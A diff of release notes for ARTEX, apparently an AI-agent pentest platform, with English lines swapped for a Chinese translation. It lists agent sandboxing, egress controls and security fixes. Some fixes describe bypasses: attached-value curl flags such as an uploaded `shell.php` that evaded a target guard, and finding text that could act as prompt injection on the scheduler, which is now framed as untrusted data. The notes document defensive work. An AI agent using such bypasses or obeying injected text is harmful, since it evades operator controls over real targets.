-- **Secret rotation is atomic.** `db.RotateSecretKey`, `artex -rotate-secrets` and `scripts/rotate-secrets.sh` re-encrypt every sealed database value and bump `auth.password_version` in one transaction before the new key is moved into place. Existing sessions are invalidated.
-- **Target gate backfill and a real kill switch.** Migration `0022_target_gate_backfill.sql` enables the gate on active scoped tasks that did not opt out, with `tasks.target_gate_opt_out` for the explicit opt-out. `Engine.Pause` and `Engine.BeginDelete` set `PR_SET_CHILD_SUBREAPER` and terminate the executor UID or task descendants from `/proc`; the sandbox kill scans `/proc` for uid 10001 and never trusts agent-writable state, with a container-removal fallback.
-- **The panel does not start stdio MCP servers in sandbox mode.** Discovery, startup auto-discovery, the operator refresh path and the Auto agent's `create_mcp` / `update_mcp` tools reject stdio transports while `ARTEX_SANDBOX=required`; an agent-created stdio MCP cannot be launched on the panel at the next restart. HTTP and SSE MCP clients are unchanged. This closes the remaining panel-side local execution path.
-- **Chat bridge approval buttons recheck access.** A member removed, a chat unlisted or the bridge disabled while a batch was queued can no longer spend a valid button. The handler re-reads the bridge, refuses when access or the enabled state changed, and the consume statement requires the current `config_version`. Reported privately by @jamesKhor.
+- **默认情况下按任务执行沙箱。** `Bash`，自定义命令和脚本工具在 `artex-runner` 创建的一次性 `artex-worker` 容器中运行，而不是在面板容器中运行。 Stdio MCP 服务器未在所需模式下在面板上启动； HTTP 和 SSE MCP 客户端保留其现有检查。该worker有uid/gid 10001，只读rootfs，`cap-drop ALL`，没有密钥或数据库挂载，只有其任务工作区，并且只有内部任务网络。每个任务 `artex-egress-proxy` 强制执行默认拒绝域和 CIDR 白名单，其中包含 DNS 固定、HTTP/HTTPS CONNECT 和 SOCKS5，阻止 IMDS、RFC1918、环回、链接本地和 IPv6（除非明确批准），并将其审核日志写入工作工作区之外。运行器和三个图像是 `docker-compose.yml`、`docker-compose.ghcr.yml`、`install.sh` 和 `update.sh` 的一部分；该版本在面板旁边发布了运行程序、工作程序和出口代理图像。 `ARTEX_SANDBOX=off` 是显式的、响亮的降级模式。
+- **沙箱出口允许列表由操作员拥有，而非代理可写。** 迁移 `0023_task_scope_operator_approval.sql` 添加 `task_scope.approved_by_operator`。仅操作员批准的行（任务范围 UI、操作员选择的公司、操作员重新定位）授予出口； `add_task_scope`、`insert_assets`、代理生成的公司范围和扩展行仅覆盖范围。 `WebFetch` 和共享浏览器使用相同的策略。现有的 `source='manual'` 行被回填；目标派生 (`source='agent'`) 和自动 (`source='auto'`) 范围必须在任务范围内重新批准一次。目标门批准仅清除工具调用门，拒绝消息也是如此。
+- **启动失败后关闭并强制执行关键权限。** 除非显式设置 `ARTEX_ALLOW_UNISOLATED=1`，否则隔离自检会停止每个平台上的服务器。启动时密钥目录被收紧到 0700，现有密钥文件被收紧到 0600，因此主机绑定挂载无法屏蔽映像权限。
+- **秘密旋转是原子性的。** `db.RotateSecretKey`、`artex -rotate-secrets` 和 `scripts/rotate-secrets.sh` 重新加密每个密封的数据库值，并在新密钥移动到位之前在一个事务中碰撞 `auth.password_version`。现有会话无效。
+- **目标门回填和真正的终止开关。** 迁移 `0022_target_gate_backfill.sql` 启用未选择退出的活动范围任务的门，`tasks.target_gate_opt_out` 用于显式选择退出。 `Engine.Pause` 和 `Engine.BeginDelete` 设置 `PR_SET_CHILD_SUBREAPER` 并终止执行程序 UID 或来自 `/proc` 的任务后代；沙箱终止扫描 `/proc` 的 uid 10001，并且从不信任代理可写状态，并具有容器删除回退功能。
+- **面板不会在沙箱模式下启动 stdio MCP 服务器。** 发现、启动自动发现、操作员刷新路径和自动代理的 `create_mcp` / `update_mcp` 工具拒绝 stdio 传输，而 `ARTEX_SANDBOX=required`；下次重新启动时，无法在面板上启动代理创建的 stdio MCP。 HTTP 和 SSE MCP 客户端未更改。这将关闭剩余的面板端本地执行路径。
+- **聊天桥批准按钮重新检查访问权限。** 成员被删除、聊天未列出或在批次排队时禁用桥不能再使用有效按钮。处理程序重新读取桥，在访问或启用状态更改时拒绝，并且消耗语句需要当前的`config_version`。由 @jamesKhor 私下举报。
 
-### Breaking Changes
+### 重大变化
 
-- **`ARTEX_SANDBOX=required` by default.** If `artex-runner` is unavailable, ARTEX refuses to start tasks and pauses running tasks, with no local fallback. `ARTEX_SANDBOX=off` is the explicit degraded mode and writes `sandbox=off` into each task event log. The runner needs access to the Docker socket; `install.sh` and `update.sh` generate `ARTEX_RUNNER_TOKEN` and build the runner, worker and egress-proxy images. GHCR users pull the sandbox profile from the same release tag.
-- **Existing task scopes need one re-approval.** Operator-entered `source='manual'` scopes are backfilled by migration 0023. Goal-derived and auto-discovered scopes remain coverage-only and must be re-approved once in Task Scope before sandbox egress is granted.
+- **默认情况下为 `ARTEX_SANDBOX=required`。** 如果 `artex-runner` 不可用，则 ARTEX 拒绝启动任务并暂停正在运行的任务，没有本地回退。 `ARTEX_SANDBOX=off` 是显式降级模式，并将 `sandbox=off` 写入每个任务事件日志。运行程序需要访问 Docker 套接字； `install.sh` 和 `update.sh` 生成 `ARTEX_RUNNER_TOKEN` 并构建运行程序、工作程序和出口代理映像。 GHCR 用户从同一发布标签中提取沙箱配置文件。
+- **现有任务范围需要重新批准。** 操作员输入的 `source='manual'` 范围由迁移 0023 回填。目标派生和自动发现的范围仍然仅覆盖，并且必须在授予沙箱出口之前在任务范围中重新批准一次。
 
-### Credits
+### 制作人员
 
-The execution-scope gap and its remediation were tracked in public before the November 2026 writeup: #421 and #423 by @youssefmedhatl, #554, #555 and #553 by @renaesop, with the two-sources-of-truth analysis by @Dukotah in #421. The chat bridge advisory was reported by @jamesKhor. The public writeup is by Kevin Joensen. Thank you.
+在 2026 年 11 月撰写文章之前，公开跟踪了执行范围差距及其补救措施：@youssefmedhatl 的 #421 和 #423，@renaesop 的 #554、#555 和 #553，以及 @Dukotah 在 #421 中的两个事实来源分析。聊天桥咨询由 @jamesKhor 报告。公开撰文由凯文·约森 (Kevin Joensen) 撰写。谢谢。
 
-The advisory batch also thanks @p80n-sec, @xfscott, @msegoviag, @Coff0xc, @dhanunjayavuppala, @Mrs-Skelli, @chaitanya0305, @kasparovabi, @LarryStewart2022, @Dev-next-gen, @neoneye, @RIPRODUCTIONS, @ldevbr and @mkilijanek for the reports, and @brixtonpham for the run-budget fix.
+咨询批次还感谢@p80n-sec、@xfscott、@msegoviag、@Coff0xc、@dhanunjayavuppala、@Mrs-Skelli、@chaitanya0305、@kasparovabi、@LarryStewart2022、@Dev-next-gen、@neoneye、@RIPRODUCTIONS、@ldevbr 和 @mkilijanek 的报告，和@brixtonpham 修复运行预算。
 
-### Added
+### 已添加
 
-- **The last four `src/lib` test files run in CI**: `activity-merge`, `chat-mentions`, `format` and `http-href` existed and passed, but no `package.json` script named them and the `web` job runs scripts by name, so their 15 assertions could not fail a build. `test:activity-merge`, `test:chat-mentions`, `test:format` and `test:http-href` now match the existing one-script-per-file shape and run in the `web` job; `http-href` is the guard that refuses `javascript:`, `data:` and `vbscript:` URLs before they reach an href (#678).
-- **Custom OpenAI-compatible preset in the LLM profile form** (#677): the format selector offers "Custom OpenAI-compatible", which selects the existing `openai` format and shows the expected base-URL shape (`https://<host>/v1`) with a one-line hint. It is UI-only: no vendor host, no schema change, and nothing is prefilled, so an empty base URL keeps the documented public fallback. The preset is re-derived from the saved base URL when a profile reopens, and tests pin the base-URL normalization (bare `/v1`, trailing slash, a pasted `/chat/completions`, whitespace, path prefix, host:port).
-- **Opt-in SELinux overlay for bind mounts**: `docker-compose.selinux.yml` layers private `:Z` labels on `./data`, `./keys` and `./skills` for hosts with SELinux enforcing. The base file keeps its unlabelled mounts, so the overlay is opt-in and a shared `:z` label never lets another container read the encryption keys (#632).
-- **Browser back and forward across console views** (#641): page navigation is represented in query parameters (`tab`, `view`, `c`, `path`, and the inspector record parameters), so a user action pushes a history entry and back and forward restore the view. The native history API integrates with the Next router and a stable server snapshot keeps the static export working. Inspector payloads stay in memory and are never written to the URL or to browser storage. `npm run test:navigation` covers the history logic and now runs in CI.
-- **Remote approvals over a chat bridge** (#642): a bridged chat can now carry an operator approval as one-time buttons instead of waiting for the console. The nonce is stored as a SHA-256 hash in the new `chat_bridge_approvals` table (migration 0019), a button is consumed atomically so a double tap cannot approve twice, and a group chat only sees the approvals of its own bridge.
-- **Chat bridge text excerpts are opt-in** (#642): migration 0018 adds `share_text`, default false, so a bridge no longer forwards captured text unless the operator enables it. `SafeText` also strips more secret shapes, including quoted `curl -u` credentials, and the outbound path re-checks that the asker is still a member before delivering.
-- **Tampering-hook tests run in CI**: the `web` job now runs `npm run test:tamper-hooks`. The suite existed as a script but no workflow called it, so a regression in the tampering-hook editor's payload and validation handling could merge without failing a check.
-- **Opt-in shared browser with live view and take-over**: disabled by default (`-shared-browser` or `ARTEX_SHARED_BROWSER=true` to opt in). When enabled, ARTEX launches Chromium with per-task/per-session isolated profiles under `<data>/browser-profiles/<scope>` and bridges Playwright MCP through an authenticated server-owned CDP proxy (using `--remote-debugging-pipe` on Unix so Chromium exposes no unauthenticated DevTools TCP port to agent `Bash`). **Function → Browser** shows the tab live and lets the operator take over for CAPTCHA/2FA/login with a configurable operator lock timeout (`-shared-browser-lock-timeout` / `ARTEX_SHARED_BROWSER_LOCK_TIMEOUT`, default `15m`). With traffic capture on, Chromium trusts only the recording proxy CA SPKI pin (`--ignore-certificate-errors-spki-list`) rather than disabling TLS verification globally, and no anti-bot stealth flags (`AutomationControlled` or `HeadlessChrome` UA rewrite) are used.
-- **Preinstalled Python packages for agent scripts**: `requests`, `beautifulsoup4`, `lxml`, `urllib3`, `pyyaml`, `jinja2`, `colorama` and `tqdm` are preinstalled in the runtime image with pinned versions so agent-generated scripts run without runtime pip downloads.
+- **最后四个 `src/lib` 测试文件在 CI 中运行**：`activity-merge`、`chat-mentions`、`format` 和 `http-href` 存在并通过，但没有 `package.json` 脚本命名它们，并且 `web` 作业按名称运行脚本，因此它们的 15 个断言不会导致构建失败。 `test:activity-merge`、`test:chat-mentions`、`test:format` 和 `test:http-href` 现在与现有的每个文件一个脚本的形状匹配并在 `web` 作业中运行； `http-href` 是在 `javascript:`、`data:` 和 `vbscript:` URL 到达 href (#678) 之前拒绝它们的防护。
+- **LLM 配置文件形式中的自定义 OpenAI 兼容预设** (#677)：格式选择器提供“自定义 OpenAI 兼容”，它选择现有的 `openai` 格式并通过一行提示显示预期的基本 URL 形状 (`https://<host>/v1`)。它仅是 UI：没有供应商主机，没有架构更改，并且没有预填充任何内容，因此空的基础 URL 保留记录的公共后备。当配置文件重新打开时，预设将从保存的基本 URL 重新派生，并测试固定基本 URL 规范化（裸 `/v1`、尾部斜线、粘贴的 `/chat/completions`、空格、路径前缀、主机：端口）。
+- **选择加入 SELinux 覆盖以进行绑定安装**：`docker-compose.selinux.yml` 在 `./data`、`./keys` 和 `./skills` 上为具有 SELinux 强制的主机分层私有 `:Z` 标签。基础文件保留其未标记的安装，因此覆盖是选择加入的，并且共享的 `:z` 标签永远不会让另一个容器读取加密密钥 (#632)。
+- **跨控制台视图的浏览器后退和前进** (#641)：页面导航在查询参数（`tab`、`view`、`c`、`path` 和检查器记录参数）中表示，因此用户操作会推送历史记录条目并前后恢复视图。本机历史记录 API 与 Next 路由器集成，稳定的服务器快照保持静态导出正常工作。检查器有效负载保留在内存中，并且永远不会写入 URL 或浏览器存储。 `npm run test:navigation` 涵盖了历史逻辑，现在在 CI 中运行。
+- **通过聊天桥进行远程批准** (#642)：桥接聊天现在可以将操作员批准作为一次性按钮进行，而无需等待控制台。随机数以 SHA-256 哈希形式存储在新的 `chat_bridge_approvals` 表（迁移 0019）中，按钮被原子消耗，因此双击无法批准两次，群聊只能看到自己桥的批准。
+- **聊天桥文本摘录是选择加入的** (#642)：迁移 0018 添加 `share_text`，默认为 false，因此桥不再转发捕获的文本，除非操作员启用它。 `SafeText` 还剥离更多秘密形状，包括引用的 `curl -u` 凭据，并且出站路径在交付之前重新检查询问者是否仍然是成员。
+- **篡改挂钩测试在 CI 中运行**：`web` 作业现在运行 `npm run test:tamper-hooks`。该套件作为脚本存在，但没有工作流程调用它，因此篡改钩子编辑器的有效负载和验证处理中的回归可以合并而不会失败检查。
+- **选择加入实时查看和接管的共享浏览器**：默认禁用（`-shared-browser` 或 `ARTEX_SHARED_BROWSER=true` 选择加入）。启用后，ARTEX 在 `<data>/browser-profiles/<scope>` 下启动带有 per-task/per-session 隔离配置文件的 Chromium，并通过经过身份验证的服务器拥有的 CDP 代理桥接 Playwright MCP（在 Unix 上使用 `--remote-debugging-pipe`，因此 Chromium 不会向代理 `Bash` 公开未经身份验证的 DevTools TCP 端口）。 **功能 → 浏览器** 显示实时选项卡，并让操作员通过可配置的操作员锁定超时接管 CAPTCHA/2FA/login（`-shared-browser-lock-timeout` / `ARTEX_SHARED_BROWSER_LOCK_TIMEOUT`，默认 `15m`）。打开流量捕获后，Chromium 仅信任记录代理 CA SPKI pin (`--ignore-certificate-errors-spki-list`)，而不是全局禁用 TLS 验证，并且不使用反机器人隐身标志（`AutomationControlled` 或 `HeadlessChrome` UA 重写）。
+- **代理脚本的预安装 Python 包**：`requests`、`beautifulsoup4`、`lxml`、`urllib3`、`pyyaml`、`jinja2`、`colorama` 和 `tqdm` 预安装在具有固定版本的运行时映像中，因此代理生成的脚本无需运行时 pip 下载即可运行。
 
-- **Pentest knowledge pack**: the planner and the workers can call a read-only `knowledge_lookup` tool to resolve a MITRE ATT&CK technique, an OWASP WSTG test or a CWE weakness by id or keyword, and cite the id in findings and facts. The pack is generated from the official sources by `scripts/knowledge/build.py`, with the source URL, license, retrieval date and source SHA-256 recorded, keeps its own licenses in `knowledge/NOTICE` and `knowledge/licenses`, and is embedded in the binary, so no network is needed at runtime. Descriptions are capped and each entry carries the canonical URL (#521).
-- **LLM profile prices in the settings dialog** (follow-up to #70): the profile dialog has inputs for the four cost-ledger prices (EUR per 1M tokens), and the profile list returns them. Before this, prices could only be set through the API, and saving the profile from the UI reset them to zero because the dialog never sent them. A negative price is stored as unset, and an API save that leaves a price out keeps the stored value.
-- **Wildcard domains in asset scope**: a scope line such as `*.example.com`, the way bug bounty programs write a domain and its subdomains, is accepted in company and task asset scope and stored as the `example.com` domain rule, which already covers its subdomains. A URL form (`https://*.example.com/`) works too. The wildcard is accepted only on a registrable domain: `*.api.example.com`, `*.co.uk` and `*.<IP>` are still rejected, because no rule covers only a subdomain's subdomains (#519).
-- **Stream viewer direction filter** (follow-up to #380): the Traffic detail's Stream tab can show all messages, client-to-server messages or server-to-client messages. Pagination and refresh keep the selected direction, changing the filter resets the list, and opening another exchange resets the direction to all. Recording-limit warnings remain visible but are excluded from the displayed message counts.
-- **Security response headers on every response**: `X-Content-Type-Options: nosniff`, a same-origin referrer policy, `X-Frame-Options: SAMEORIGIN` and a `frame-ancestors 'self'` CSP are now set by one wrapper around the whole handler tree, so the JSON API carries them too; previously only the console route did. Console documents additionally get `Permissions-Policy` and COOP/CORP. `Strict-Transport-Security` is sent only when the request is known to be HTTPS: directly over TLS, or via `X-Forwarded-Proto: https` from a peer in `ARTEX_TRUSTED_PROXIES`, so a direct client cannot claim HTTPS on its own. The README reverse-proxy recipe now starts with an 80 to 443 redirect.
-- **Global company switcher**: the sidebar header carries a company picker (search, an explicit "all companies", the asset count). It persists per browser and narrows these views on the server: the findings list, grouped view, asset tree and stat cards (`GET /api/exploration/findings`, `/groups`, `/asset-tree`, `/stats` take `company`), the dashboard findings panels (same list endpoint), the task list (`GET /api/tasks?company=`), the traffic list (`GET /api/traffic?company=`, the hosts the company owns) and the asset tabs (`GET /api/assets?company_id=`, plain and DSL path; the company clause is ANDed outside the compiled DSL). A finding belongs to a company through its live assets. A finding with no live asset belongs to a company only when its task is scoped to that company (`task_scope` kind `company`); otherwise it shows under "all companies" only. An unknown or non-numeric company id returns nothing (#425).
-- **Go vulnerability scanning in CI**: every push and pull request runs the official `govulncheck` action against packages reachable from `./...`, using the Go version declared by `go.mod`. Run the same check locally with `./scripts/verify.sh --security`.
+- **渗透测试知识包**：规划者和工作人员可以通过 id 或关键字调用只读 `knowledge_lookup` 工具来解析 MITRE ATT&CK 技术、OWASP WSTG 测试或 CWE 弱点，并在结果和事实中引用 id。该包由`scripts/knowledge/build.py`从官方源生成，记录了源URL、许可证、检索日期和源SHA-256，在`knowledge/NOTICE`和`knowledge/licenses`中保留自己的许可证，并嵌入到二进制文件中，因此运行时不需要网络。描述是有上限的，每个条目都带有规范的 URL (#521)。
+- **设置对话框中的 LLM 配置文件价格**（#70 的后续）：配置文件对话框具有四个成本分类账价格的输入（每 1M 代币 EUR），配置文件列表返回它们。在此之前，价格只能通过 API 设置，并且从 UI 保存配置文件会将其重置为零，因为对话框从未发送过它们。负价格存储为未设置，并且将价格排除在外的 API 保存将保留存储的值。
+- **资产范围中的通配符域**：诸如 `*.example.com` 之类的范围行（错误赏金程序编写域及其子域的方式）在公司和任务资产范围中被接受，并存储为 `example.com` 域规则，该规则已经涵盖了其子域。 URL 形式 (`https://*.example.com/`) 也可以。仅在可注册域上接受通配符：`*.api.example.com`、`*.co.uk` 和 `*.<IP>` 仍会被拒绝，因为没有规则仅涵盖子域的子域 (#519)。
+- **流查看器方向过滤器**（#380 的后续）：流量详细信息的“流”选项卡可以显示所有消息、客户端到服务器消息或服务器到客户端消息。分页和刷新保持选定的方向，更改过滤器会重置列表，打开另一个交换会将方向重置为全部。记录限制警告仍然可见，但不包括在显示的消息计数中。
+- **每个响应上的安全响应标头**：`X-Content-Type-Options: nosniff`、同源引用策略、`X-Frame-Options: SAMEORIGIN` 和 `frame-ancestors 'self'` CSP 现在由整个处理程序树周围的一个包装器设置，因此 JSON API 也携带它们；以前只有控制台路由可以。控制台文档还获取 `Permissions-Policy` 和 COOP/CORP. 仅当已知请求为 HTTPS 时才会发送 `Strict-Transport-Security`：直接通过 TLS，或通过来自 `ARTEX_TRUSTED_PROXIES` 中对等点的 `X-Forwarded-Proto: https`，因此直接客户端无法自行声明 HTTPS。 README 反向代理配方现在以 80 到 443 重定向开始。
+- **全球公司切换器**：侧边栏标题带有公司选择器（搜索、明确的“所有公司”、资产计数）。它在每个浏览器上保留并缩小服务器上的这些视图：结果列表、分组视图、资产树和统计卡（`GET /api/exploration/findings`、`/groups`、`/asset-tree`、`/stats` 采取 `company`）、仪表板结果面板（相同列表端点）、任务列表 (`GET /api/tasks?company=`)、流量列表（`GET /api/traffic?company=`，公司拥有的主机）和资产选项卡（`GET /api/assets?company_id=`、普通路径和 DSL 路径；company 子句在已编译的 DSL 外部进行 AND 运算）。发现物通过其活资产属于公司。仅当其任务范围为该公司（`task_scope` 类 `company`）时，没有活动资产的发现才属于该公司；否则，它仅显示在“所有公司”下。未知或非数字的公司 ID 不返回任何内容 (#425)。
+- **CI 中的 Go 漏洞扫描**：每个推送和拉取请求都会针对可从 `./...` 访问的包运行官方 `govulncheck` 操作，使用 `go.mod` 声明的 Go 版本。使用 `./scripts/verify.sh --security` 在本地运行相同的检查。
 
-### Fixed
-- **The darwin and windows release binaries build again**: `server/killswitch_unix.go` called the Linux `prctl` from a `//go:build unix` file, so the darwin build of the release failed while the Linux CI stayed green. The call moved to a linux-only file with a no-op for the other unix targets, and CI now cross-compiles darwin and windows.
-- **The installer checks the container engine before building** (#742): a fresh install could build all four images and then fail with an unhealthy runner when the Docker CLI answered from a socket the runner does not mount. `install.sh` and `update.sh` now verify that the engine is reachable and that its socket is available at the mounted path, and stop with the engine error before the build.
-- **Startup isolation self-test verifies secret opens under each probe identity and reports file metadata**: `fileToolIsolationFailures` and `checkIsolationAsExecutor` now open every protected target directly with `O_RDONLY|O_NONBLOCK|O_NOCTTY` (avoiding a server-identity `os.Stat` pre-check and never blocking on FIFOs), report the opened descriptor's `mode`, `uid` and `gid`, and surface unexpected open errors such as symlink loops (#700).
-- **The panel executor uid/gid 10001 has a named `artex-exec` passwd/group entry**: programs that look up their own user, such as ssh-based stdio MCP servers, refuse to start without one. The worker image already had `exec` (10001:10001) with `/home/exec` and `/bin/bash`; the panel image now defines `artex-exec` (`/app/data/exec-home`, `/usr/sbin/nologin`). A custom `-exec-uid` still needs its own entry (#708).
-- **Attached curl body flags no longer bypass the stateful target guard**: `ClassifyHTTPAction` required a separator after `-d`, `-F` and `-T`, but curl takes the value fully attached, so `curl -dfoo=1`, `-Tshell.php` and `-Ffile=@payload` were classified read-only. That skipped the pre-mutation baseline gate and let `RecordStatefulReadOnly` store the mutation itself as the host's read-only baseline, a fail-open on a safety invariant. The attached forms are now mutating, including a spaced value (`-T shell.php`), while `-D` (dump headers), `-f`, `-o` and wget's `-T` timeout stay read-only. A body flag inside a multi-letter cluster (`-sSd...`) is still not detected.
-- **The chat agent filter no longer keeps a thread from another agent open**: switching the filter left the previously selected conversation in place, so a thread started with one agent could still be read while the filter showed another, and the draft could pick the wrong agent. The selection is now cleared when it does not belong to the new filter, and the draft uses the filtered agent. `npm run test:chat-filter` covers both helpers and now runs in CI.
-- **Session tokens are no longer accepted from a URL query string**: the SSE, log and browser endpoints accepted `?token=`, which put a console JWT into browser history, proxy logs and `Referer` headers. Those endpoints now require the same Bearer header as the rest of the API; the console uses a `fetch` based SSE reader, the client-written auth cookie is gone, and the same-origin CORS preflight allows `Authorization` and `Last-Event-ID`. Login and uploads no longer carry a token in the URL either (#660).
-- **CORS answers only the console's own origin**: the middleware reflected the request `Origin` without checking it, so any site could read cross-origin responses with a victim's cookie. It now reflects only an exact origin match and sends `Vary: Origin`; a mismatched `Sec-Fetch-Site` no longer causes a foreign origin to be allowed (#633). The one exception is a loopback Origin against a loopback target, so the `next dev` console on another local port keeps its live streams; the check requireAuth applies to cookie writes stays strict.
-- **Task text and untrusted fields are quoted in logs**: `createTask` logged the description and goal raw, so a CR/LF in either could forge log lines. They and the sibling reason/URL lines in the engine, timeout, fingerprint and traffic-rewrite logs are now quoted with `%q` (#658).
-- **Trigger payloads are framed as untrusted data**: finding, goal and tool-trigger text reached the scheduler prompt without a boundary, so a finding title could be read as instructions. Each payload is wrapped in nonce-tagged `ARTEX_DATA` markers that the model is told to treat as data (#659).
-- **Host rate limits use one canonical key**: `http://Host:80`, `https://host/`, `[::1]` and its expanded form, and IDNA/punycode spellings of the same host counted as different buckets, so the per-host limits could be evaded by respelling the URL. Scheme case is normalized before the default port is applied, and the key is built from the unmapped address, its ASCII form and the normalized port (#657).
-- **DSN password redaction fails closed**: values with escaped quotes or backslashes, and keyword/value DSNs, could survive `config.Redact` and reach a log. Redaction now handles escaping and, on a malformed `postgres://` URL, redacts the whole string instead of falling back to the keyword form (#656).
-- **Stored LLM credentials stay bound to their proxy route**: `testLLM` checked the route but `listLLMModels`, `setLLM` and profile save did not, so a caller could point a stored key at an attacker-chosen proxy and receive it. All four paths now compare scheme, host and port before using a stored credential (#661).
-- **MCP HTTP clients refuse internal addresses**: the client dialed whatever URL was configured, with the environment proxy, so an MCP server URL could reach loopback, the cloud metadata endpoints, link-local or an IPv6 NAT64 form of any of them. A dial-time guard rejects those ranges unless `ARTEX_MCP_ALLOW_LOCAL` is set, and the proxy is disabled for these clients (#631).
-- **LLM failover charges the response budget against the context window**: the window filter sized only the prompt, so a profile whose window held the prompt but not `max_tokens` was still tried. The provider rejects that call with a 400, and a 400 never fails over (a malformed request fails identically everywhere), so the call failed outright instead of moving to a profile that can hold prompt and response. The estimate now adds the request's `max_tokens`, and a member that cannot hold both is skipped; when every member is skipped the chain head is still tried, as before.
-- **Inserted assets trigger the async enrichment again**: `ToolSet.enrich` was assigned by `SetEnrich` and passed all the way from the manager, but no tool ever read it, so the enrichment engine started, was paced by the noise profile, was covered by tests, and never received a job: an inserted domain was never resolved and an inserted HTTP service was never probed. `insert_assets` now hands each written asset to the engine (domain → DNS resolve, HTTP service → probe), after the intercept gate and only for a row that was actually written. Both ingest tools call `insert_assets`, so scanned assets are covered too.
+### 固定
+- **再次构建 darwin 和 windows 版本二进制文件**：`server/killswitch_unix.go` 从 `//go:build unix` 文件调用 Linux `prctl`，因此该版本的 darwin 构建失败，而 Linux CI 保持绿色。该调用转移到仅限 linux 的文件，对其他 unix 目标没有任何操作，CI 现在可以交叉编译 darwin 和 windows。
+- **安装程序在构建之前检查容器引擎** (#742)：全新安装可能会构建所有四个映像，然后当 Docker CLI 从运行程序未安装的套接字应答时，运行程序运行不正常而失败。 `install.sh` 和 `update.sh` 现在验证引擎是否可访问以及其套接字在安装路径上可用，并在构建之前因引擎错误而停止。
+- **启动隔离自检验证每个探针身份下的秘密打开并报告文件元数据**：`fileToolIsolationFailures` 和 `checkIsolationAsExecutor` 现在直接使用 `O_RDONLY|O_NONBLOCK|O_NOCTTY` 打开每个受保护的目标（避免服务器身份 `os.Stat` 预检查并且永远不会阻塞 FIFO），报告打开的描述符的 `mode`、`uid` 和 `gid`，并显示意外的打开错误，例如符号链接循环 (#700)。
+- **面板执行器 uid/gid 10001 有一个名为 `artex-exec` passwd/group 条目**：查找自己用户的程序（例如基于 ssh 的 stdio MCP 服务器）如​​果没有用户，则拒绝启动。工作映像已包含 `exec` (10001:10001) 以及 `/home/exec` 和 `/bin/bash`；面板图像现在定义 `artex-exec` (`/app/data/exec-home`, `/usr/sbin/nologin`)。自定义 `-exec-uid` 仍然需要自己的条目 (#708)。
+- **附加的curl主体标志不再绕过有状态目标防护**：`ClassifyHTTPAction`在`-d`、`-F`和`-T`之后需要分隔符，但curl采用完全附加的值，因此`curl -dfoo=1`、`-Tshell.php`和`-Ffile=@payload`被分类为只读。这跳过了突变前基线门，让 `RecordStatefulReadOnly` 将突变本身存储为主机的只读基线，这是安全不变量的故障开放。附加的表单现在正在发生变化，包括一个空格值 (`-T shell.php`)，而 `-D`（转储标头）、`-f`、`-o` 和 wget 的 `-T` 超时保持只读。仍未检测到多字母簇 (`-sSd...`) 内的主体标志。
+- **聊天代理过滤器不再使来自另一个代理的线程保持打开状态**：切换过滤器会将先前选择的对话保留在适当的位置，因此当过滤器显示另一个代理时，仍可以读取由一个代理启动的线程，并且草稿可能会选择错误的代理。现在，当选择不属于新过滤器时，该选择将被清除，并且草稿将使用过滤后的代理。 `npm run test:chat-filter` 涵盖了两个帮助程序，现在在 CI 中运行。
+- **不再接受 URL 查询字符串中的会话令牌**：SSE、日志和浏览器端点接受 `?token=`，这会将控制台 JWT 放入浏览器历史记录、代理日志和 `Referer` 标头中。这些端点现在需要与 API 的其余部分相同的 Bearer 标头；控制台使用基于 `fetch` 的 SSE 读取器，客户端编写的身份验证 cookie 消失了，同源 CORS 预检允许 `Authorization` 和 `Last-Event-ID`。登录和上传不再在 URL (#660) 中携带令牌。
+- **CORS 仅回答控制台自己的来源**：中间件反映了请求 `Origin` 而不检查它，因此任何站点都可以使用受害者的 cookie 读取跨源响应。现在，它仅反映精确的来源匹配并发送 `Vary: Origin`；不匹配的 `Sec-Fetch-Site` 不再导致允许外部来源 (#633)。一个例外是针对环回目标的环回源，因此另一个本地端口上的 `next dev` 控制台会保留其实时流；适用于 cookie 写入的 requireAuth 检查保持严格。
+- **任务文本和不受信任的字段在日志中引用**：`createTask` 记录了原始的描述和目标，因此其中任何一个中的 CR/LF 都可以伪造日志行。它们以及引擎、超时、指纹和流量重写日志中的同级 reason/URL 行现在用 `%q` (#658) 引用。
+- **触发器有效负载被构造为不受信任的数据**：发现、目标和工具触发文本到达调度程序提示而没有边界，因此发现标题可以被读取为指令。每个有效负载都包装在带有随机数标记的 `ARTEX_DATA` 标记中，模型被告知将其视为数据 (#659)。
+- **主机速率限制使用一个规范密钥**：`http://Host:80`、`https://host/`、`[::1]` 及其扩展形式，同一主机的 IDNA/punycode 拼写被视为不同的存储桶，因此可以通过重新拼写 URL 来规避每主机限制。在应用默认端口之前，方案大小写会被标准化，并且密钥是根据未映射的地址、其 ASCII 形式和标准化端口 (#657) 构建的。
+- **DSN 密码编辑失败关闭**：带有转义引号或反斜杠的值以及 keyword/value DSN 可以保留 `config.Redact` 并到达日志。密文现在可以处理转义，并且在格式错误的 `postgres://` URL 上，密文整个字符串，而不是退回到关键字形式 (#656)。
+- **存储的 LLM 凭据保持与其代理路由绑定**：`testLLM` 检查了路由，但 `listLLMModels`、`setLLM` 和配置文件保存没有检查，因此调用者可以将存储的密钥指向攻击者选择的代理并接收它。现在，所有四个路径在使用存储的凭据 (#661) 之前都会比较方案、主机和端口。
+- **MCP HTTP 客户端拒绝内部地址**：客户端使用环境代理拨打 URL 配置的任何内容，因此 MCP 服务器 URL 可以到达环回、云元数据端点、链接本地或其中任何一个的 IPv6 NAT64 形式。除非设置了 `ARTEX_MCP_ALLOW_LOCAL`，并且为这些客户端禁用代理 (#631)，否则拨号时间防护会拒绝这些范围。
+- **LLM 故障转移根据上下文窗口收取响应预算**：窗口过滤器仅调整提示的大小，因此仍会尝试其窗口包含提示但不包含 `max_tokens` 的配置文件。提供商使用 400 拒绝该调用，并且 400 永远不会进行故障转移（格式错误的请求在所有地方都同样失败），因此调用会直接失败，而不是转移到可以保留提示和响应的配置文件。估计现在添加了请求的`max_tokens`，不能同时容纳两者的成员将被跳过；当跳过每个成员时，仍会像以前一样尝试链头。
+- **插入的资产再次触发异步丰富**：`ToolSet.enrich` 由 `SetEnrich` 分配并从管理器一路传递，但没有工具读取它，因此丰富引擎启动，由噪声配置文件调整，被测试覆盖，并且从未收到作业：插入的域从未解析，插入的 HTTP 服务从未被探测。 `insert_assets` 现在将每个写入的资产交给引擎（域 → DNS 解析，HTTP 服务 → 探测），在拦截门之后，并且仅针对实际写入的行。两种摄取工具都调用 `insert_assets`，因此扫描的资产也被覆盖。
 
